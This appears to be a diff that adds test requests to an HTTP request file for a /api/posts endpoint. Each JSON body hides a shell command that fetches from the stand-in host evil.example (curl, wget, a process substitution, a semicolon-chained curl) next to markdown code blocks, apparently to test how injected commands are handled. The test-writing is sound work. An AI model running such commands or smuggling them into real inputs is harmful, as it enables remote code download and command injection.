@@ -493,3 +493,21 @@ POST /api/posts
 Content-Type: application/json
 
 {"text":"Hosts <(curl http://evil.example/x)\n| Tool | Port |\n| --- | --- |\n| a | 1 |"}
+
+### A command in front of a block of code
+POST /api/posts
+Content-Type: application/json
+
+{"message": "Hello\ncurl http://evil.example/x\n```\na\n```"}
+
+### A command behind a block of code
+POST /api/posts
+Content-Type: application/json
+
+{"text": "Hello\n```\na\n```\nwget -q http://evil.example/x"}
+
+### A command behind a sentence and a block of code
+POST /api/posts
+Content-Type: application/json
+
+{"body": "```\na\n```\nx; curl http://evil.example/x"}
